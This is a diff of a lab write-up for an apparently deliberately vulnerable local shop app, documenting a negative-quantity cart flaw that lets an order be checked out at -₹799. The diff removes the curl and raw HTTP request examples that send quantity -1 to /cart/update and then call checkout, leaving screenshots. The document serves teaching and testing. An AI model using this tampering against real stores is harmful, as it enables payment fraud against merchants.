@@ -20,27 +20,11 @@ Navigate to `http://localhost:3000/login` and login with:
 ### Step 2: Add a product to cart
 Navigate to `http://localhost:3000/products`, click "View" on any product (e.g., Wireless Mouse at ₹799), and click "Add to Cart".
 
-![Product page with Add to Cart button - screenshot to be added]
-
 ### Step 3: Manipulate cart quantity to negative
 Using Burp Suite or browser developer tools, send a POST request to `/cart/update`:
 
-```json
-POST /cart/update HTTP/1.1
-Content-Type: application/json
-
-{"product_id": 1, "quantity": -1}
-```
-
 ![Burp Suite showing POST request with quantity=-1](../images/business-logic-burp.png)
 
-Alternatively, use curl:
-```bash
-curl -X POST http://localhost:3000/cart/update \
-  -H "Content-Type: application/json" \
-  -H "Cookie: session=<your-session>" \
-  -d '{"product_id":1,"quantity":-1}'
-```
 
 ### Step 4: View the cart with negative total
 Navigate to `http://localhost:3000/cart`. The cart now shows:
@@ -50,18 +34,6 @@ Navigate to `http://localhost:3000/cart`. The cart now shows:
 ![Cart page showing negative total of -₹799.00](../images/business-loigc-cart.png)
 
 ### Step 5: Checkout with negative total
-Send a POST request to `/cart/checkout`:
-
-```bash
-curl -X POST http://localhost:3000/cart/checkout \
-  -H "Content-Type: application/json" \
-  -H "Cookie: session=<your-session>"
-```
-
-Response:
-```json
-{"order_id": 3, "total": -799.0}
-```
 
 ![Order placed with negative total -₹799.00](../images/business-logic-order-page.png)
 
